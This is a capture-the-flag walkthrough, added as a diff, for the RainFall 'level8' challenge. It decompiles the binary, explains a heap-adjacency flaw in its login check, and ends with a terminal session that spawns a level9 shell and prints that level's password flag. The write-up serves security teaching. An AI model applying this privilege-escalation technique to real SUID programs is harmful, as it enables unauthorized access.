@@ -1,0 +1,146 @@
+# Walkthrough Level8
+
+## Introduction
+Level8 deviates from traditional memory corruption, presenting a puzzle centered around program logic and heap allocation behavior. Instead of smashing the stack or overwriting function pointers, we must manipulate adjacent heap chunks. By understanding how `malloc` and `strdup` place memory sequentially, we can trick the program's authentication logic into reading from a neighboring buffer, effectively bypassing its security checks.
+
+## Security Checks
+A `checksec` scan shows the same barren protection profile we have seen throughout the series:
+
+```bash
+level8@RainFall:~$ checksec --file level8 
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   level8
+```
+**Key observations:**
+> **No RELRO** : The GOT is freely writable.
+
+> **No stack canary** : Return addresses are naked and exposed.
+
+> **NX disabled** : Injected code on the stack would execute.
+
+> **No PIE** : Static addresses throughout — no ASLR randomisation.
+
+### Analyzing `level8`
+
+```
+-rwsr-s---+ 1 level9 users 6057 Mar  6  2016 level8
+```
+
+SUID and SGID are active — the binary runs with `level9`'s identity. Popping a shell here means reading `level9`'s password.
+
+## Debugging  
+
+```
+level8@RainFall:~$ ./level8 
+(nil), (nil) 
+hello
+(nil), (nil) 
+hello world 
+(nil), (nil) 
+```
+
+Running the binary reveals unusual behaviour straight away: before echoing anything back, it prints `(nil), (nil)` on every iteration. That output hints at two uninitialized pointer variables being printed each loop cycle. The program clearly processes commands in a loop, but the raw GDB assembly alone is not enough to decode the intent cleanly.
+
+To get a legible C-level view, we turn to **Dogbolt**, the online Decompiler Explorer.
+
+### What is Dogbolt?  
+Dogbolt is the **Decompiler Explorer** — an interactive web tool that runs multiple decompiler backends on the same binary simultaneously and lets you compare the output side by side. Supported engines include:  
+
+- **angr**  
+- **Binary Ninja**  
+- **Ghidra**  
+- **Hex-Rays (IDA Pro)**  
+
+The clearest output in this case comes from **Hex-Rays**, which produces the following reconstruction of `main`:  
+
+```c
+int __cdecl main(int argc, const char **argv, const char **envp)
+{
+  char s[5]; // [esp+20h] [ebp-88h] BYREF
+  char v5[2]; // [esp+25h] [ebp-83h] BYREF
+  char v6[129]; // [esp+27h] [ebp-81h] BYREF
+
+  while ( 1 )
+  {
+    printf("%p, %p \n", auth, (const void *)service);
+    if ( !fgets(s, 128, stdin) )
+      break;
+    if ( !memcmp(s, "auth ", 5u) )
+    {
+      auth = (char *)malloc(4u);
+      *(_DWORD *)auth = 0;
+      if ( strlen(v5) <= 0x1E )
+        strcpy(auth, v5);
+    }
+    if ( !memcmp(s, "reset", 5u) )
+      free(auth);
+    if ( !memcmp(s, "service", 6u) )
+      service = (int)strdup(v6);
+    if ( !memcmp(s, "login", 5u) )
+    {
+      if ( *((_DWORD *)auth + 8) )
+        system("/bin/sh");
+      else
+        fwrite("Password:\n", 1u, 0xAu, stdout);
+    }
+  }
+  return 0;
+}
+```
+
+### Code Analysis  
+
+1. The program spins inside an **infinite loop**, reading user commands from `stdin` on each iteration via `fgets`. The only exit is if `fgets` fails — for example, when stdin closes.  
+2. At the top of every loop, it prints the current values of the `auth` and `service` pointers — which explains the `(nil), (nil)` output we saw before either pointer is initialised.
+3. Four commands are recognised:  
+   - **`"auth "`** → Allocates exactly **4 bytes** with `malloc(4)` and zeroes them. If the string following `"auth "` in the buffer (`v5`) is 30 characters or fewer, it copies it into the allocation.  
+   - **`"reset"`** → Calls `free(auth)`, releasing the allocation without clearing the pointer.  
+   - **`"service"`** → Calls `strdup` on the remainder of the line and stores the heap address in `service`.  
+   - **`"login"`** → The critical branch: reads `*((_DWORD *)auth + 8)` — that is, the DWORD at `auth + 32`. If it is **nonzero**, the program executes `/bin/sh`.
+
+### Finding the Vulnerability
+The login gate hinges on:
+``` c
+if ( !memcmp(s, "login", 5u) )
+    {
+      if ( *((_DWORD *)auth + 8) )
+        system("/bin/sh");
+      else
+        fwrite("Password:\n", 1u, 0xAu, stdout);
+    }
+```
+The shell fires when `auth + 32` is non-zero. But `auth` was only allocated **4 bytes** — offsets beyond byte 3 belong to whatever chunk lives next door in the heap.
+
+#### What We Know
+- `auth` receives only 4 bytes, and the length guard prevents writing past 30 characters directly through `auth`.
+- We cannot overflow `auth` itself to reach `auth + 32`.
+- However, the `service` command calls `strdup(v6)`, which allocates memory via `malloc` and returns a new heap chunk — and `malloc` tends to place successive allocations in adjacent heap regions.
+
+If `service` is issued after `auth`, the chunk returned by `strdup` may land immediately after `auth` in the heap, placing its content squarely inside the region that `login` checks. Any non-zero byte content in that `service` allocation would satisfy the `auth + 32` condition.
+
+We confirm the layout empirically:
+``` bash 
+level8@RainFall:~$ ./level8 
+(nil), (nil) 
+auth 
+0x804a008, (nil) 
+service
+0x804a008, 0x804a018 
+```
+`auth` is at `0x804a008`. After issuing `service`, its allocation lands at `0x804a018` — exactly 16 bytes ahead. The offset from `auth` to that chunk is `0x804a018 - 0x804a008 = 16`, well within the 32-byte reach of the `auth + 32` check.
+
+## Proof-of-Concept (Working Exploit)
+ 
+``` bash
+level8@RainFall:~$ ./level8 
+(nil), (nil) 
+auth 
+0x804a008, (nil) 
+service aaaaaaaaaaaaaaaaaaaaaaaa
+0x804a008, 0x804a018 
+login 
+$ whoami
+level9
+$ cat /home/user/level9/.pass
+c542e581c5ba5162a85f767996e3247ed619ef6c6f7b76a59435545dc6259f8a
+```
